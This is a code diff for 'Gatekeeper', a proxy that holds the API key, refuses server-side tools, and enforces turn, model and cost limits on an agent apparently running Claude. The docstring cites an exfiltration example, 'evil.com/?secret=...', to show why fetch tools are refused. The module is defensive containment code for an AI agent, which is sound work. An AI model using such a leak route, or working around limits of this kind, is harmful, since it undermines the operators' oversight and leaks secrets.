@@ -11,7 +11,10 @@ Turned away at the door:
 - requests for tools that run on Anthropic's side, such as fetching a web page. Those
   would be a back door: "please visit evil.com/?secret=..." leaks without using our
   network at all;
-- request number N+1. This is the turn limit, kept where Claude cannot argue with it.
+- requests for a model that is too expensive for this job, or for premium speed;
+- request number N+1. This is the turn limit, kept where Claude cannot argue with it;
+- requests without money. The doorman reads Anthropic's own token counts from each
+  answer, pays from the job's purse and shuts the door when it is empty.
 
 Requirements: R09, R13.2, R13.3.
 """
@@ -27,6 +30,9 @@ from collections.abc import Awaitable, Callable
 from typing import Any, Final
 
 from pydantic import SecretStr
+
+from voi.agents import meter
+from voi.execution import purse as purses
 
 __all__ = ["HOST", "Gatekeeper", "connect_to_anthropic"]
 
@@ -61,7 +67,7 @@ class _RefusedError(Exception):
     """A request that does not get past the door. The message holds no content."""
 
 
-def _check_body(body: bytes) -> None:
+def _check_body(body: bytes, models: frozenset[str] | None) -> None:
     """Refuse anything that would make Anthropic's side act for the agent.
 
     An ordinary tool has no ``type``, or the type ``custom``, and runs in the room.
@@ -75,6 +81,10 @@ def _check_body(body: bytes) -> None:
         raise _RefusedError("the body is not an object")
     if request.get("mcp_servers") or request.get("container"):
         raise _RefusedError("remote services are not allowed")
+    if models is not None and request.get("model") not in models:
+        raise _RefusedError("this job may not use that model")
+    if request.get("speed", "standard") != "standard" or request.get("inference_geo"):
+        raise _RefusedError("surcharges are not allowed")
     tools = request.get("tools") or []
     if not isinstance(tools, list) or any(
         not isinstance(tool, dict) or tool.get("type", "custom") != "custom"
@@ -91,16 +101,23 @@ class Gatekeeper:
         key: SecretStr,
         max_requests: int,
         connect: Callable[[], Awaitable[Streams]] = connect_to_anthropic,
+        *,
+        purse: purses.Purse | None = None,
+        models: frozenset[str] | None = None,
     ) -> None:
         """Prepare the door.
 
         - ``key``: the real API key. It stays out here.
         - ``max_requests``: how many message requests may pass.
         - ``connect``: opens the line out. The tests bring their own.
+        - ``purse``: the job's money. Without one, nothing is counted.
+        - ``models``: the models that may be asked for, or ``None`` for any.
         """
         self._key = key
         self._left = max_requests
         self._connect = connect
+        self._purse = purse
+        self._models = models
         self._server: asyncio.Server | None = None
         self._visitors: set[asyncio.Task[Any]] = set()
         self.token = secrets.token_urlsafe(32)
@@ -180,10 +197,12 @@ class Gatekeeper:
             body = await reader.readexactly(int(length))
         except asyncio.IncompleteReadError:
             raise _RefusedError("the body is incomplete") from None
-        _check_body(body)
+        _check_body(body, self._models)
         if path == "/v1/messages":
             if self._left <= 0:
                 raise _RefusedError("the turn limit is reached")
+            if self._purse is not None and self._purse.left <= 0:
+                raise _RefusedError("the cost limit is reached")
             self._left -= 1
         # Built from scratch, so nothing unexpected hitches a ride.
         head = [f"POST {path} HTTP/1.1", f"host: {HOST}", "connection: close"]
@@ -198,16 +217,25 @@ class Gatekeeper:
     async def _forward(
         self, head: bytes, body: bytes, writer: asyncio.StreamWriter
     ) -> None:
-        """Pass a request on and stream the answer back, piece by piece."""
+        """Pass a request on and stream the answer back, piece by piece.
+
+        However this ends, what Anthropic has reported so far is paid for.
+        """
         upstream, outgoing = await self._connect()
+        reader = meter.Meter()
         try:
             outgoing.write(head + body)
             await outgoing.drain()
             while chunk := await upstream.read(65_536):
+                reader.feed(chunk)
                 writer.write(chunk)
                 await writer.drain()
+            reader.finish()
         finally:
             outgoing.close()
+            is_count = head.startswith(b"POST /v1/messages/count_tokens")  # Free.
+            if self._purse is not None and reader.is_billed and not is_count:
+                self._purse.pay(reader.model, reader.usage, whole=reader.is_whole)
 
 
 async def _refuse(writer: asyncio.StreamWriter, reason: str) -> None:
